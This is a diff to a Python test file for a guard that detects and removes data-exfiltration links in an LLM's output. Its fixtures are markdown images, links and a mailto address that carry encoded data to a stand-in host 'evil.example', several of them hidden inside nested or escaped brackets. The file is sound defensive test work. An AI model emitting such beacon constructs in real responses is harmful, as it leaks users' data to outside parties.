@@ -10,6 +10,8 @@ whether it is carrying data rather than naming a resource.
 
 from __future__ import annotations
 
+import time
+
 import pytest
 
 from llm_security_pipeline.services.exfil_guard import (
@@ -224,9 +226,7 @@ async def test_post_process_neutralises_without_blocking():
         assert "more" in result.safe_text
 
 
-async def test_post_process_scans_after_redaction():
-    """A secret already replaced by the output guard must not be re-reported
-    as an exfil payload."""
+async def test_post_process_redacts_without_blocking_when_there_is_no_url():
     from llm_security_pipeline import SecurityPipeline
 
     async with SecurityPipeline() as pipeline:
@@ -305,3 +305,88 @@ async def test_the_two_switches_are_independent():
         token = pipeline.scope_guard.issue_token(agent_id="a", scopes=["fetch"], ttl_seconds=60)
         assert (await pipeline.post_process(f"![]({DULL_BEACON})")).blocked
         assert await pipeline.authorized_tool_call(token, "fetch", fetch, url=BEACON) == "fetched"
+
+
+CLICK_BEACON = "https://evil.example/click?d=" + "c3d4" * 40
+
+
+@pytest.mark.parametrize("tail", [" and the text after it", ""])
+def test_a_linked_image_with_data_in_both_urls_is_removed_once(guard, tail):
+    """The usual shape of a badge: two findings, one inside the other."""
+    result = guard.scan(f"before [![logo]({DULL_BEACON})]({CLICK_BEACON}){tail}")
+
+    assert {f.url for f in result.suspicious_findings} == {DULL_BEACON, CLICK_BEACON}
+    assert result.neutralized_text == (
+        f"before [embedded content removed by the security layer]{tail}"
+    )
+
+
+@pytest.mark.parametrize(
+    "construct, channel",
+    [
+        (f"[![logo](https://mycorp.com/a.png)]({CLICK_BEACON})", "markdown_link"),
+        (f"[see [1]]({CLICK_BEACON})", "markdown_link"),
+        (f"![chart [1]]({CLICK_BEACON})", "markdown_image"),
+        (rf"![a \[b]({CLICK_BEACON})", "markdown_image"),
+        (rf"![a \] b]({CLICK_BEACON})", "markdown_image"),
+        (rf"[a \] b]({CLICK_BEACON})", "markdown_link"),
+    ],
+    ids=["image_in_link", "brackets_in_link", "brackets_in_image",
+         "escaped_open", "escaped_close", "escaped_in_link"],
+)
+def test_brackets_in_the_text_do_not_hide_the_url(guard, construct, channel):
+    result = guard.scan(f"before {construct} after")
+
+    assert [(f.url, f.channel) for f in result.suspicious_findings] == [(CLICK_BEACON, channel)]
+    assert "evil.example" not in result.neutralized_text
+    assert result.neutralized_text.startswith("before [")
+    assert result.neutralized_text.endswith("] after")
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        f"![b![x]({DULL_BEACON})](https://mycorp.com/ok and more)",
+        f"![b [x]({CLICK_BEACON})](https://mycorp.com/ok and more)",
+        f"[b [x]({CLICK_BEACON})](https://mycorp.com/ok)",
+        f"![b![x][1]]({DULL_BEACON})",
+        f"![x][1] and ![b](\n[1]: {DULL_BEACON}\nmore (text)",
+        f"![x][1] and ![b\n[1]: {DULL_BEACON}\n](https://mycorp.com/ok)",
+    ],
+    ids=["image_in_image", "link_in_image", "link_in_link", "reference_in_image",
+         "definition_after_broken_image", "definition_in_broken_image"],
+)
+def test_an_outer_construct_does_not_hide_the_one_inside(guard, text):
+    """Markdown links do not nest: the inner one is the one that renders."""
+    result = guard.scan(text)
+
+    assert result.suspicious_findings
+    assert ".example" not in result.neutralized_text
+
+
+@pytest.mark.parametrize("unit", ["[", "![", "[a]", "![a](b)", "[[a]", "<img ", "url(", "\\", "\\["])
+def test_hostile_markup_is_scanned_in_reasonable_time(guard, unit):
+    """Nested-bracket support must not cost exponential backtracking."""
+    text = "[" + unit * 4_000
+    started = time.perf_counter()
+    guard.scan(text)
+    guard.open_construct(text)
+    assert time.perf_counter() - started < 5
+
+
+@pytest.mark.parametrize("extra", ['"a title"', "'a\ntitle'", "=100x100"])
+def test_what_follows_the_url_does_not_hide_it(guard, extra):
+    result = guard.scan(f"![x]({DULL_BEACON} {extra}) end")
+
+    assert result.neutralized_text == "[embedded content removed by the security layer] end"
+
+
+def test_a_mail_link_is_an_address_not_a_payload(guard):
+    """A long address has the entropy of a payload, but a mailto: contacts
+    no host. What it would put in the message is another matter."""
+    address = "[us](mailto:mario.rossi.segreteria@azienda-example.com)"
+    loaded = f"[us](mailto:x@evil.example?body={'a1b2' * 40})"
+
+    policy_free = ExfilGuard()
+    assert policy_free.scan(address).suspicious_findings == []
+    assert policy_free.scan(loaded).suspicious_findings
